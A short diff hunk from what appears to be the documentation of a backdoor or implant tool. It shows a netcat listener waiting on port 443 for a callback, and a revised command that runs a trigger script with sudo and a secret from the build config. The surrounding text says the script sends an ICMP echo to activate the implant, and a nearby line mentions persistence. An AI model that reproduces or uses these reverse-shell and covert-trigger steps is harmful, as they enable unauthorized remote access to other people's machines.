@@ -165,7 +165,7 @@ persistence path.
 nc -lvnp 443
 
 # From anywhere (must use target's IP as source or run on target):
-python3 scripts/trigger.py <target_ip>
+sudo -E TRIGGER_SECRET=<32-char secret from config.mk> python3 scripts/trigger.py <target_ip>
 ```
 
 The trigger sends ICMP echo with:
